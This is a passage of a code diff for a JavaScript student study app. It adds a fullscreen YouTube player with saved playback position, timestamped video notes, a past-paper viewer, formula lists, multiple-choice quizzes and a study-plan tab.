style="color:${isBookmarked?'var(--am)':'var(--tx3)'}"></i></button></div>`}).join("");
   b.innerHTML=html;
 }
+
+/* ═══ FULLSCREEN VIDEO PLAYER ═══ */
 window.playVideo=async function(sid,vid){
-  const v=VIDEOS[sid]&&VIDEOS[sid][vid];if(!v)return;
+  const v=VIDEOS[sid]?.[vid];if(!v)return;
   if(!v.ytId){toast("No video URL");return}
   if(!PROGRESS.watched)PROGRESS.watched={};
   PROGRESS.watched[sid+"_"+vid]=Date.now();
-  await update(ref(db,"progress/"+ME.uid),{watched:PROGRESS.watched});
+  await update(ref(db,"progress/"+ME.uid),{watched:PROGRESS.watched}).catch(()=>{});
   setTimeout(checkAchievements,500);
   startVideoWatch(sid,vid);
-  openSheet(`<h3><i class="fab fa-youtube" style="color:#ff0000;margin-right:8px"></i>${esc(v.title||"Video")}</h3><div style="width:100%;aspect-ratio:16/9;border-radius:14px;overflow:hidden;background:#000;box-shadow:0 8px 30px rgba(0,0,0,.6);"><iframe src="https://www.youtube.com/embed/${v.ytId}?autoplay=1&rel=0" style="width:100%;height:100%;border:none;" allow="autoplay; encrypted-media" allowfullscreen></iframe></div><div style="display:flex;gap:8px;margin-top:12px;"><button class="btn1" style="flex:1;background:#ff0000;" onclick="window.open('https://www.youtube.com/watch?v=${v.ytId}','_blank')"><i class="fab fa-youtube"></i> YouTube</button><button class="btn1" style="flex:1;background:var(--bg4);" onclick="closeSheet()">Close</button></div>`);
+  openFullscreenPlayer(sid,vid,v);
 };
+
+async function openFullscreenPlayer(sid,vid,v){
+  document.getElementById("lx-vp")?.remove();
+  const posKey=sid+"_"+vid;
+  const savedPos=VIDEO_POS[posKey]?.pos||0;
+  const savedSpeed=VIDEO_POS[posKey]?.speed||1;
+  currentPlayerInfo={sid,vid,videoData:v,savedPos,savedSpeed};
+  
+  const player=document.createElement("div");
+  player.id="lx-vp";
+  player.innerHTML=`
+    <div class="vp-ctrl" style="position:absolute;top:0;left:0;right:0;z-index:2;padding:calc(10px + env(safe-area-inset-top)) 12px 14px;display:flex;align-items:center;gap:10px;background:linear-gradient(180deg,rgba(0,0,0,.85),rgba(0,0,0,0));">
+      <button id="lx-vp-close" style="width:40px;height:40px;border-radius:50%;background:rgba(255,255,255,.15);color:#fff;font-size:17px;backdrop-filter:blur(10px);"><i class="fas fa-arrow-left"></i></button>
+      <div style="flex:1;min-width:0;color:#fff;">
+        <div style="font-size:14px;font-weight:800;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">${esc(v.title||"Video")}</div>
+        <div style="font-size:11px;color:rgba(255,255,255,.7);margin-top:2px;">${esc(SUBJECTS[sid]?.name||"")} · ${esc(v.tag||"Lesson")}</div>
+      </div>
+      <button id="lx-vp-speed" style="width:40px;height:40px;border-radius:50%;background:rgba(255,255,255,.15);color:#fff;font-size:11px;font-weight:800;backdrop-filter:blur(10px);">${savedSpeed}x</button>
+      <button id="lx-vp-bookmark" style="width:40px;height:40px;border-radius:50%;background:rgba(255,255,255,.15);color:#fff;font-size:16px;backdrop-filter:blur(10px);"><i class="fa${BOOKMARKS[posKey]?"s":"r"} fa-bookmark" style="${BOOKMARKS[posKey]?"color:#f0b232":""}"></i></button>
+    </div>
+    <div style="flex:1;display:flex;align-items:center;justify-content:center;position:relative;overflow:hidden;">
+      <div id="ytPlayerContainer" style="width:100%;height:100%;"></div>
+    </div>
+    <div class="vp-ctrl" style="position:absolute;bottom:0;left:0;right:0;z-index:2;padding:14px 12px calc(18px + env(safe-area-inset-bottom));display:flex;gap:8px;justify-content:center;background:linear-gradient(0deg,rgba(0,0,0,.85),rgba(0,0,0,0));">
+      <button id="lx-vp-notes" class="btn1" style="flex:1;max-width:160px;padding:12px;background:rgba(255,255,255,.15);backdrop-filter:blur(10px);font-size:13px;"><i class="fas fa-pen"></i> Notes</button>
+      <button id="lx-vp-mark" class="btn1" style="flex:1;max-width:160px;padding:12px;font-size:13px;"><i class="fas fa-check"></i> Mark Done</button>
+    </div>
+  `;
+  document.body.appendChild(player);
+  
+  document.getElementById("lx-vp-close").onclick=()=>{saveVideoPosition();player.remove();endVideoWatch();clearInterval(playerSaveInterval);ytPlayer=null;ytPlayerReady=false;renderHome()};
+  
+  document.getElementById("lx-vp-bookmark").onclick=function(){
+    toggleBookmark(sid,vid);
+    setTimeout(()=>{const bm=!!BOOKMARKS[posKey];const icon=this.querySelector("i");icon.className=`fa${bm?"s":"r"} fa-bookmark`;icon.style.color=bm?"#f0b232":""},300);
+  };
+  
+  document.getElementById("lx-vp-notes").onclick=()=>openPlayerNotes(sid,vid);
+  
+  document.getElementById("lx-vp-mark").onclick=()=>{toast("Marked done ✅");saveVideoPosition();setTimeout(()=>{player.remove();endVideoWatch();clearInterval(playerSaveInterval);ytPlayer=null;ytPlayerReady=false;renderHome()},600)};
+  
+  document.getElementById("lx-vp-speed").onclick=function(){
+    const speeds=[0.5,0.75,1,1.25,1.5,1.75,2];
+    const cur=ytPlayerReady&&ytPlayer?ytPlayer.getPlaybackRate():1;
+    const next=speeds[(speeds.indexOf(cur)+1)%speeds.length]||1;
+    if(ytPlayerReady&&ytPlayer)ytPlayer.setPlaybackRate(next);
+    this.textContent=next+"x";
+    saveVideoPosition();
+  };
+  
+  // Auto-hide controls
+  let hideTimer;
+  const resetHide=()=>{player.classList.remove("hide-ctrl");clearTimeout(hideTimer);hideTimer=setTimeout(()=>player.classList.add("hide-ctrl"),3500)};
+  resetHide();
+  player.addEventListener("touchstart",resetHide,{passive:true});
+  player.addEventListener("mousemove",resetHide,{passive:true});
+  
+  // Init YT player
+  initYTPlayer(v.ytId,savedPos,savedSpeed);
+  
+  // Save position every 10s
+  playerSaveInterval=setInterval(saveVideoPosition,10000);
+}
+
+function loadYTAPI(){
+  return new Promise(resolve=>{
+    if(window.YT&&window.YT.Player){resolve();return}
+    if(ytApiLoaded){const check=setInterval(()=>{if(window.YT&&window.YT.Player){clearInterval(check);resolve()}},200);return}
+    ytApiLoaded=true;
+    window.onYouTubeIframeAPIReady=()=>resolve();
+    const tag=document.createElement("script");
+    tag.src="https://www.youtube.com/iframe_api";
+    document.head.appendChild(tag);
+  });
+}
+
+async function initYTPlayer(videoId,startAt,speed){
+  await loadYTAPI();
+  const container=document.getElementById("ytPlayerContainer");
+  if(!container)return;
+  ytPlayer=new YT.Player("ytPlayerContainer",{
+    videoId,
+    playerVars:{autoplay:1,rel:0,modestbranding:1,fs:0,playsinline:1,start:Math.floor(startAt||0)},
+    events:{
+      onReady:e=>{
+        ytPlayerReady=true;
+        if(speed!==1)e.target.setPlaybackRate(speed);
+        e.target.playVideo();
+      },
+      onStateChange:e=>{
+        if(e.data===YT.PlayerState.ENDED){handleVideoEnded()}
+      }
+    }
+  });
+}
+
+function handleVideoEnded(){
+  if(!currentPlayerInfo)return;
+  const {sid,vid}=currentPlayerInfo;
+  // Find next video
+  const vids=Object.entries(VIDEOS[sid]||{}).map(([v,vv])=>({vid:v,...vv})).sort((a,b)=>(a.order||0)-(b.order||0)||(a.ts||0)-(b.ts||0));
+  const idx=vids.findIndex(v=>v.vid===vid);
+  const next=vids[idx+1];
+  if(next&&next.ytId){
+    saveVideoPosition();
+    document.getElementById("lx-vp")?.remove();
+    clearInterval(playerSaveInterval);
+    ytPlayer=null;ytPlayerReady=false;
+    // Mark as watched & play next
+    setTimeout(()=>playVideo(sid,next.vid),500);
+  }else{
+    toast("All videos completed! 🎉");
+    saveVideoPosition();
+    document.getElementById("lx-vp")?.remove();
+    clearInterval(playerSaveInterval);
+    ytPlayer=null;ytPlayerReady=false;
+    renderHome();
+  }
+}
+
+function saveVideoPosition(){
+  if(!currentPlayerInfo||!ytPlayerReady||!ytPlayer||!ME)return;
+  try{
+    const pos=ytPlayer.getCurrentTime()||0;
+    const dur=ytPlayer.getDuration()||0;
+    const speed=ytPlayer.getPlaybackRate()||1;
+    if(dur>0){
+      update(ref(db,`videopos/${ME.uid}/${currentPlayerInfo.sid}_${currentPlayerInfo.vid}`),{pos,dur,speed,ts:Date.now()}).catch(()=>{});
+    }
+  }catch(e){}
+}
+
+window.openPlayerNotes=async function(sid,vid){
+  const key=sid+"_"+vid;
+  const notes=Object.entries(VIDEO_NOTES[key]||{}).map(([nid,n])=>({nid,...n})).sort((a,b)=>(a.ts||0)-(b.ts||0));
+  const curTime=ytPlayerReady&&ytPlayer?Math.floor(ytPlayer.getCurrentTime()||0):0;
+  let html=`<h3><i class="fas fa-pen" style="margin-right:8px;color:var(--vi);"></i>Video Notes</h3>`;
+  html+=`<p style="font-size:12px;color:var(--tx2);margin-bottom:12px;">Current position: ${fmtD(curTime)}</p>`;
+  html+=`<button class="btn1" style="margin-bottom:12px;" onclick="addVideoNote('${sid}','${vid}',${curTime})"><i class="fas fa-plus"></i> Add Note at ${fmtD(curTime)}</button>`;
+  if(!notes.length)html+=`<div class="empty" style="padding:30px 20px;"><i class="fas fa-pen"></i><p>No notes yet. Tap above to add.</p></div>`;
+  else html+=notes.map(n=>`<div style="padding:10px 12px;background:var(--bg3);border-radius:10px;margin-bottom:8px;display:flex;gap:8px;align-items:flex-start;"><button onclick="jumpToVideoTime(${n.ts||0})" style="padding:4px 8px;background:var(--vi);color:#fff;border-radius:6px;font-size:11px;font-weight:700;flex-shrink:0;">${fmtD(n.ts||0)}</button><div style="flex:1;font-size:13px;">${esc(n.text||"")}</div><button onclick="deleteVideoNote('${sid}','${vid}','${n.nid}')" style="color:var(--rd);font-size:13px;padding:4px;"><i class="fas fa-trash"></i></button></div>`).join("");
+  openSheet(html);
+};
+
+window.jumpToVideoTime=function(t){
+  if(ytPlayerReady&&ytPlayer){ytPlayer.seekTo(t,true);ytPlayer.playVideo()}
+  closeSheet();
+};
+
+window.addVideoNote=async function(sid,vid,ts){
+  const r=await SW.fire({title:"Add Note at "+fmtD(ts),input:"textarea",inputPlaceholder:"Note text...",showCancelButton:true,confirmButtonText:"Save",inputValidator:v=>!v?"Write something":null});
+  if(!r.value)return;
+  const key=sid+"_"+vid;
+  const nRef=push(ref(db,`videonotes/${ME.uid}/${key}`));
+  await set(nRef,{text:r.value,ts,createdAt:Date.now()});
+  toast("Note added ✅");
+  openPlayerNotes(sid,vid);
+};
+
+window.deleteVideoNote=async function(sid,vid,nid){
+  await remove(ref(db,`videonotes/${ME.uid}/${sid}_${vid}/${nid}`));
+  toast("Deleted");
+  openPlayerNotes(sid,vid);
+};
+
 window.toggleBookmark=async function(sid,vid){const key=sid+"_"+vid;const r=ref(db,`bookmarks/${ME.uid}/${key}`);const s=await get(r);if(s.exists()){await remove(r);toast("Removed")}else{await set(r,{sid,vid,ts:Date.now()});toast("Saved ✅")}};
 
+/* ═══ PAST PAPERS ═══ */
+window.openPapers=function(sid){
+  const papers=Object.entries(PAPERS[sid]||{}).map(([pid,p])=>({pid,...p})).sort((a,b)=>(b.year||0)-(a.year||0));
+  let html=`<h3><i class="fas fa-file-pdf" style="margin-right:8px;color:var(--rd);"></i>Past Papers — ${esc(SUBJECTS[sid]?.name||"")}</h3>`;
+  if(meIsAdmin())html+=`<div class="add-inline" onclick="addPaper('${sid}')"><i class="fas fa-plus"></i> Add Paper</div>`;
+  if(!papers.length)html+=`<div class="empty" style="padding:30px 20px;"><i class="fas fa-file-pdf"></i><p>No papers yet${meIsAdmin()?" — add the first one above":""}</p></div>`;
+  else html+=papers.map(p=>`<div class="paper-item" onclick="viewPaper('${p.url}','${esc(p.title)}')"><div class="pic"><i class="fas fa-file-pdf"></i></div><div class="pinfo"><b>${esc(p.title)}</b><small>${p.year||""} · ${esc(p.type||"Paper")}</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;"></i></div>`).join("");
+  openSheet(html);
+};
+
+window.viewPaper=function(url,title){
+  closeSheet();
+  openSheet(`<h3>${esc(title)}</h3><div style="width:100%;height:70vh;border-radius:14px;overflow:hidden;background:var(--bg3);margin-bottom:12px;"><iframe src="https://docs.google.com/viewer?url=${encodeURIComponent(url)}&embedded=true" style="width:100%;height:100%;border:none;"></iframe></div><div style="display:flex;gap:8px;"><button class="btn1" onclick="window.open('${url}','_blank')"><i class="fas fa-external-link-alt"></i> Open</button><button class="btn1" style="background:var(--bg4)" onclick="closeSheet()">Close</button></div>`);
+};
+
+window.addPaper=async function(sid){
+  const r=await SW.fire({title:"Add Past Paper",html:`<input id="ppTitle" class="swal2-input" placeholder="Paper title (e.g. 2023 O/L)"><input id="ppUrl" class="swal2-input" placeholder="PDF URL" style="margin-top:8px"><input id="ppYear" class="swal2-input" type="number" placeholder="Year" style="margin-top:8px"><select id="ppType" class="swal2-select" style="margin-top:8px;width:100%"><option>Past Paper</option><option>Model Paper</option><option>Marking Scheme</option></select>`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("ppTitle").value.trim();const u=document.getElementById("ppUrl").value.trim();if(!t||!u){Swal.showValidationMessage("Title & URL required");return false}return{title:t,url:u,year:parseInt(document.getElementById("ppYear").value)||null,type:document.getElementById("ppType").value}}});
+  if(!r.value)return;
+  const pRef=push(ref(db,"pastpapers/"+sid));
+  await set(pRef,{...r.value,ts:Date.now()});
+  toast("Paper added ✅");
+  openPapers(sid);
+};
+
+/* ═══ FORMULAS ═══ */
+window.openFormulas=function(sid){
+  const formulas=Object.entries(FORMULAS[sid]||{}).map(([fid,f])=>({fid,...f}));
+  let html=`<h3><i class="fas fa-square-root-variable" style="margin-right:8px;color:var(--cy);"></i>Formulas — ${esc(SUBJECTS[sid]?.name||"")}</h3>`;
+  if(meIsAdmin())html+=`<div class="add-inline" onclick="addFormula('${sid}')"><i class="fas fa-plus"></i> Add Formula</div>`;
+  if(!formulas.length)html+=`<div class="empty" style="padding:30px 20px;"><i class="fas fa-square-root-variable"></i><p>No formulas yet${meIsAdmin()?" — add the first one above":""}</p></div>`;
+  else html+=formulas.map(f=>`<div class="formula-item"><div style="display:flex;justify-content:space-between;align-items:center;"><h5>${esc(f.title||"Formula")}</h5>${meIsAdmin()?`<button onclick="delFormula('${sid}','${f.fid}')" style="color:var(--rd);font-size:12px;"><i class="fas fa-trash"></i></button>`:""}</div><div class="content">${esc(f.content||"")}</div>${f.note?`<div style="font-size:11.5px;color:var(--tx3);margin-top:6px;">${esc(f.note)}</div>`:""}</div>`).join("");
+  openSheet(html);
+};
+
+window.addFormula=async function(sid){
+  const r=await SW.fire({title:"Add Formula",html:`<input id="fTitle" class="swal2-input" placeholder="Title (e.g. Quadratic)"><textarea id="fContent" class="swal2-textarea" placeholder="Formula (e.g. x = (-b ± √(b²-4ac)) / 2a)" style="min-height:80px;margin-top:8px;"></textarea><input id="fNote" class="swal2-input" placeholder="Note (optional)" style="margin-top:8px;">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("fTitle").value.trim();const c=document.getElementById("fContent").value.trim();if(!t||!c){Swal.showValidationMessage("Title & content required");return false}return{title:t,content:c,note:document.getElementById("fNote").value.trim()}}});
+  if(!r.value)return;
+  const fRef=push(ref(db,"formulas/"+sid));
+  await set(fRef,{...r.value,ts:Date.now()});
+  toast("Added ✅");
+  openFormulas(sid);
+};
+
+window.delFormula=async function(sid,fid){
+  await remove(ref(db,"formulas/"+sid+"/"+fid));
+  toast("Deleted");
+  openFormulas(sid);
+};
+
+/* ═══ QUIZZES / MOCK EXAM ═══ */
+window.openQuizzes=function(sid){
+  const quizzes=Object.entries(QUIZZES[sid]||{}).map(([qid,q])=>({qid,...q}));
+  let html=`<h3><i class="fas fa-clipboard-question" style="margin-right:8px;color:var(--am);"></i>Quizzes — ${esc(SUBJECTS[sid]?.name||"")}</h3>`;
+  if(meIsAdmin())html+=`<div class="add-inline" onclick="addQuiz('${sid}')"><i class="fas fa-plus"></i> Add Quiz</div>`;
+  if(!quizzes.length)html+=`<div class="empty" style="padding:30px 20px;"><i class="fas fa-clipboard-question"></i><p>No quizzes yet${meIsAdmin()?" — add one above":""}</p></div>`;
+  else html+=quizzes.map(q=>`<div class="paper-item" onclick="startQuiz('${sid}','${q.qid}')"><div class="pic" style="background:linear-gradient(135deg,#a06cff,#e8457c)"><i class="fas fa-clipboard-question"></i></div><div class="pinfo"><b>${esc(q.title||"Quiz")}</b><small>${(q.questions||[]).length} questions</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;"></i></div>`).join("");
+  openSheet(html);
+};
+
+window.addQuiz=async function(sid){
+  const r=await SW.fire({title:"Create Quiz",input:"text",inputPlaceholder:"Quiz title (e.g. Algebra Basics)",showCancelButton:true,confirmButtonText:"Next"});
+  if(!r.value)return;
+  closeSheet();
+  const questions=[];
+  let more=true;
+  while(more){
+    const q=await SW.fire({title:`Question ${questions.length+1}`,html:`<input id="qqQ" class="swal2-input" placeholder="Question"><input id="qqA" class="swal2-input" placeholder="Option A" style="margin-top:6px"><input id="qqB" class="swal2-input" placeholder="Option B" style="margin-top:6px"><input id="qqC" class="swal2-input" placeholder="Option C" style="margin-top:6px"><input id="qqD" class="swal2-input" placeholder="Option D" style="margin-top:6px"><select id="qqCorrect" class="swal2-select" style="margin-top:8px;width:100%"><option value="0">Correct: A</option><option value="1">Correct: B</option><option value="2">Correct: C</option><option value="3">Correct: D</option></select>`,showCancelButton:true,confirmButtonText:"Add",showDenyButton:true,denyButtonText:"Finish",preConfirm:()=>{const q2=document.getElementById("qqQ").value.trim();const opts=["qqA","qqB","qqC","qqD"].map(id=>document.getElementById(id).value.trim());if(!q2||opts.some(o=>!o)){Swal.showValidationMessage("Fill all fields");return false}return{question:q2,options:opts,correct:parseInt(document.getElementById("qqCorrect").value)}}});
+    if(q.isConfirmed&&q.value){questions.push(q.value)}
+    else if(q.isDenied){more=false}
+    else{more=false}
+    if(questions.length>=20){more=false}
+  }
+  if(!questions.length){toast("No questions added");return}
+  const qRef=push(ref(db,"quizzes/"+sid));
+  await set(qRef,{title:r.value,questions,ts:Date.now()});
+  toast("Quiz created ✅");
+  openQuizzes(sid);
+};
+
+let quizState=null;
+window.startQuiz=async function(sid,qid){
+  const q=(QUIZZES[sid]||{})[qid];
+  if(!q||!q.questions?.length){toast("Quiz empty");return}
+  quizState={sid,qid,quiz:q,answers:{},idx:0,started:Date.now()};
+  closeSheet();
+  renderQuizQuestion();
+};
+
+function renderQuizQuestion(){
+  const {quiz,answers,idx}=quizState;
+  const q=quiz.questions[idx];
+  const total=quiz.questions.length;
+  const progress=Math.round(((idx+1)/total)*100);
+  let html=`<div style="margin-bottom:6px;display:flex;justify-content:space-between;align-items:center;"><h3>${esc(quiz.title)}</h3><span style="font-size:12px;color:var(--tx2)">${idx+1}/${total}</span></div>`;
+  html+=`<div style="height:4px;background:var(--bg3);border-radius:2px;margin-bottom:16px;overflow:hidden;"><div style="height:100%;width:${progress}%;background:linear-gradient(90deg,#a06cff,#e8457c);transition:width .3s;"></div></div>`;
+  html+=`<div class="quiz-q"><div class="qnum">Question ${idx+1}</div><div class="qtext">${esc(q.question)}</div>`;
+  q.options.forEach((opt,i)=>{const sel=answers[idx]===i;html+=`<div class="quiz-opt ${sel?'sel':''}" onclick="selectQuizOption(${i})"><div class="rad">${String.fromCharCode(65+i)}</div><div style="flex:1;font-size:13.5px;">${esc(opt)}</div></div>`});
+  html+=`</div>`;
+  html+=`<div style="display:flex;gap:8px;margin-top:12px;">${idx>0?`<button class="btn1" style="background:var(--bg4)" onclick="quizPrev()"><i class="fas fa-arrow-left"></i> Back</button>`:""}${idx<total-1?`<button class="btn1" onclick="quizNext()" ${answers[idx]===undefined?"disabled":""}>Next <i class="fas fa-arrow-right"></i></button>`:`<button class="btn1" onclick="finishQuiz()" ${Object.keys(answers).length<total?"disabled":""}><i class="fas fa-check"></i> Finish</button>`}</div>`;
+  openSheet(html);
+}
+
+window.selectQuizOption=function(i){quizState.answers[quizState.idx]=i;renderQuizQuestion()};
+window.quizPrev=function(){quizState.idx--;renderQuizQuestion()};
+window.quizNext=function(){quizState.idx++;renderQuizQuestion()};
+
+window.finishQuiz=function(){
+  const {quiz,answers}=quizState;
+  let correct=0;const results=[];
+  quiz.questions.forEach((q,i)=>{const isCorrect=answers[i]===q.correct;if(isCorrect)correct++;results.push({q,ans:answers[i],isCorrect})});
+  const score=Math.round((correct/quiz.questions.length)*100);
+  const dur=Math.round((Date.now()-quizState.started)/60000);
+  const resultRef=push(ref(db,`quizresults/${ME.uid}/${quizState.sid}`));
+  set(resultRef,{qid:quizState.qid,score,correct,total:quiz.questions.length,dur,ts:Date.now()});
+  let html=`<h3>Quiz Complete!</h3>`;
+  html+=`<div style="text-align:center;padding:20px;background:linear-gradient(135deg,${score>=70?'#22c55e,#4ae3d0':'#f0b232,#f15c6d'});border-radius:16px;color:#fff;margin-bottom:16px;"><div style="font-size:48px;font-weight:900;font-family:'Inter';">${score}%</div><div style="font-size:14px;margin-top:6px;">${correct}/${quiz.questions.length} correct</div><div style="font-size:12px;opacity:.85;margin-top:4px;">Took ${dur} min</div></div>`;
+  html+=results.map((r,i)=>`<div class="quiz-q"><div class="qnum">Q${i+1} ${r.isCorrect?'<span style="color:var(--gn)">✓</span>':'<span style="color:var(--rd)">✗</span>'}</div><div class="qtext">${esc(r.q.question)}</div>${r.q.options.map((o,j)=>{const cls=j===r.q.correct?"correct":(j===r.ans?"wrong":"");return`<div class="quiz-opt ${cls}"><div class="rad">${String.fromCharCode(65+j)}</div><div style="flex:1;font-size:13px;">${esc(o)}</div></div>`}).join("")}</div>`).join("");
+  html+=`<button class="btn1" style="margin-top:12px;" onclick="closeSheet()">Done</button>`;
+  openSheet(html);
+};
+
+/* ═══ NOTES ═══ */
+window.openNotes=async function(sid){
+  const s=SUBJECTS[sid];const notes=NOTES[sid]||"";
+  const r=await SW.fire({title:"Notes · "+esc(s?.name||""),input:"textarea",inputValue:notes,inputPlaceholder:"Write your notes here...",showCancelButton:true,confirmButtonText:"Save",customClass:{input:"notes-textarea"}});
+  if(r.isConfirmed){await set(ref(db,"notes/"+ME.uid+"/"+sid),r.value||"");toast("Notes saved ✅")}
+};
+
+/* ═══ STUDY TAB ═══ */
 function renderStudy(){
   const b=$("homeBody");
-  let html=`<div style="display:flex;gap:6px;padding:10px 14px 4px;overflow-x:auto;">${[["goals","Today","fa-bullseye"],["timetable","Timetable","fa-calendar"],["tasks","Tasks","fa-list-check"],["focus","Focus","fa-stopwatch"]].map(([k,n,ic])=>`<button class="chip ${studyTab===k?'on':''}" onclick="setStudyTab('${k}')" style="flex-shrink:0;"><i class="fas ${ic}" style="margin-right:5px"></i>${n}</button>`).join("")}</div>`;
+  let html=`<div style="display:flex;gap:6px;padding:10px 14px 4px;overflow-x:auto;">${[["goals","Today","fa-bullseye"],["timetable","Timetable","fa-calendar"],["tasks","Tasks","fa-list-check"],["focus","Focus","fa-stopwatch"],["plan","Study Plan","fa-wand-magic-sparkles"]].map(([k,n,ic])=>`<button class="chip ${studyTab===k?'on':''}" onclick="setStudyTab('${k}')" style="flex-shrink:0;"><i class="fas ${ic}" style="margin-right:5px"></i>${n}</button>`).join("")}</div>`;
   if(studyTab==="goals"){
     const tk=todayKey();const goals=Object.entries(DAILY_GOALS[tk]||{}).map(([gid,g])=>({gid,...g})).sort((a,b)=>(a.done?1:-1)-(b.done?1:-1)||(a.ts||0)-(b.ts||0));const done=goals.filter(g=>g.done).length;
     html+=`<div style="padding:14px 16px 6px;"><h2 style="font-size:22px;font-weight:800;"><i class="fas fa-bullseye" style="color:var(--vi);margin-right:8px;"></i>Today's Goals</h2><p style="color:var(--tx2);font-size:13px;margin-top:4px;">${done}/${goals.length} completed · ${new Date().toLocaleDateString([],{weekday:'long',day:'numeric',month:'short'})}</p></div>`;
@@ -710,31 +1022,60 @@ function renderStudy(){
     html+=`<div class="day-tabs">${days.map((d,i)=>`<button class="day-tab ${curDay===i?'on':''}" onclick="setDay(${i})">${d}</button>`).join("")}</div>`;
     const dayData=TIMETABLE[curDay]||{};const periods=Object.entries(dayData).map(([pid,p])=>({pid,...p})).sort((a,b)=>(a.start||"").localeCompare(b.start||""));
     if(!periods.length)html+=`<div class="empty" style="padding:50px 20px"><i class="fas fa-calendar"></i><h3>No classes</h3><p>${meIsAdmin()?"Add timetable entries from Admin":"Timetable not set yet"}</p></div>`;
-    else html+=periods.map(p=>{const subjName=p.subject?(SUBJECTS[p.subject]?.name||p.subject):"";return`<div class="period" style="border-left-color:${p.color||'#a06cff'}"><div class="time"><div class="t1">${esc(p.start||"--")}</div><div class="t2">${esc(p.end||"")}</div></div><div class="body"><h4>${esc(p.title||subjName||"Class")}</h4>${p.note?`<p>${esc(p.note)}</p>`:""}${subjName?`<span class="tag vi">${esc(subjName)}</span>`:""}</div></div>`}).join("");
+    else{const tk=todayKey();html+=periods.map(p=>{const subjName=p.subject?(SUBJECTS[p.subject]?.name||p.subject):"";const att=(ATTENDANCE[tk]||{})[p.pid];const cls=att?(att.status==="present"?"present":att.status==="absent"?"absent":""):"";const ic=att?(att.status==="present"?"fa-check":att.status==="absent"?"fa-times":"fa-question"):"fa-question";return`<div class="period" style="border-left-color:${p.color||'#a06cff'}"><div class="time"><div class="t1">${esc(p.start||"--")}</div><div class="t2">${esc(p.end||"")}</div></div><div class="body"><h4>${esc(p.title||subjName||"Class")}</h4>${p.note?`<p>${esc(p.note)}</p>`:""}${subjName?`<span class="tag vi">${esc(subjName)}</span>`:""}</div>${curDay===today?`<button class="att-btn ${cls}" onclick="toggleAttendance('${p.pid}')"><i class="fas ${ic}"></i></button>`:""}</div>`}).join("")}
   }else if(studyTab==="tasks"){
     const tasks=Object.entries(TASKS).map(([tid,t])=>({tid,...t})).sort((a,b)=>(a.done?1:-1)-(b.done?1:-1)||(a.due||0)-(b.due||0));
     if(!tasks.length)html+=`<div class="empty" style="padding:50px 20px"><i class="fas fa-list-check"></i><h3>No tasks</h3><p>Add tasks to stay on track</p><button class="btn1" style="margin-top:16px;max-width:220px;" onclick="newTask()"><i class="fas fa-plus"></i> Add Task</button></div>`;
     else{html+=`<div class="add-inline" onclick="newTask()"><i class="fas fa-plus"></i> Add Task</div>`;html+=tasks.map(t=>{const overdue=!t.done&&t.due&&t.due<Date.now();return`<div class="task-card ${t.done?'done':''}"><div class="chk" onclick="toggleTask('${t.tid}')"><i class="fas fa-check"></i></div><div class="body"><b>${esc(t.text||"Task")}</b>${t.due?`<small><i class="fas fa-clock"></i> ${new Date(t.due).toLocaleDateString()}${overdue?" · overdue":""}</small>`:""}</div><button class="ib" style="width:32px;height:32px;font-size:13px;" onclick="delTask('${t.tid}')"><i class="fas fa-trash" style="color:var(--rd)"></i></button></div>`}).join("")}
   }else if(studyTab==="focus"){
-    const tk=new Date().toDateString();
-    const todayMin=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).reduce((a,s)=>a+(s.min||0),0);
-    const todaySessions=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).length;
+    const tk=new Date().toDateString();const todayMin=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).reduce((a,s)=>a+(s.min||0),0);const todaySessions=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).length;
     const subjOpts=Object.entries(SUBJECTS).map(([sid,s])=>`<option value="${sid}">${esc(s.name)}</option>`).join("");
     html+=`<div style="padding:14px 16px;text-align:center;"><h2 style="font-size:22px;font-weight:800;"><i class="fas fa-stopwatch" style="color:var(--vi);margin-right:8px;"></i>Focus Timer</h2><p style="color:var(--tx2);font-size:13px;margin-top:4px;">Stay focused. Get things done.</p></div>`;
     html+=`<div class="focus-box"><div id="timerDisplay" class="timer-display">${timerState.running?fmtD(timerState.sec-Math.floor((Date.now()-timerState.start)/1000)):fmtD(timerState.sec||0)}</div><p style="color:var(--tx2);font-size:13px;margin-top:10px;">${timerState.running?"Stay focused! 🎯":"Ready when you are"}</p></div>`;
     if(!timerState.running)html+=`<div class="fld" style="padding:0 16px;"><label>Subject (optional)</label><select class="inp" id="focusSubject" style="padding:13px 16px;"><option value="">— None —</option>${subjOpts}</select></div><div class="chips" style="justify-content:center;padding:8px 16px 20px;">${[[25,"25 min"],[45,"45 min"],[60,"60 min"]].map(([m,n])=>`<button class="chip" onclick="startFocus(${m})"><i class="fas fa-play" style="margin-right:5px;"></i>${n}</button>`).join("")}</div>`;
     else html+=`<div style="padding:0 16px;"><button class="btn1" style="background:var(--rd);" onclick="stopFocus()"><i class="fas fa-stop"></i> Stop Timer</button></div>`;
     html+=`<div style="margin:16px;padding:14px;background:var(--bg3);border-radius:16px;display:flex;gap:12px;text-align:center;"><div style="flex:1;"><b style="font-size:24px;display:block;color:var(--vi);font-family:'Inter';">${todayMin}</b><small style="font-size:11px;color:var(--tx2);">MINUTES TODAY</small></div><div style="flex:1;border-left:1px solid var(--bd);"><b style="font-size:24px;display:block;color:var(--cy);font-family:'Inter';">${todaySessions}</b><small style="font-size:11px;color:var(--tx2);">SESSIONS</small></div></div>`;
+  }else if(studyTab==="plan"){
+    html+=`<div style="padding:14px 16px;"><h2 style="font-size:22px;font-weight:800;"><i class="fas fa-wand-magic-sparkles" style="color:var(--am);margin-right:8px;"></i>Study Plan</h2><p style="color:var(--tx2);font-size:13px;margin-top:4px;">Auto-generate study schedule</p></div>`;
+    const exams=Object.entries(EXAMS||{}).map(([eid,e])=>({eid,...e})).filter(e=>e.date>Date.now()).sort((a,b)=>a.date-b.date);
+    if(!exams.length)html+=`<div class="empty" style="padding:50px 20px"><i class="fas fa-calendar-days"></i><h3>No upcoming exams</h3><p>Admin should add exams first</p></div>`;
+    else{
+      const exam=exams[0];const daysLeft=Math.ceil((exam.date-Date.now())/86400000);
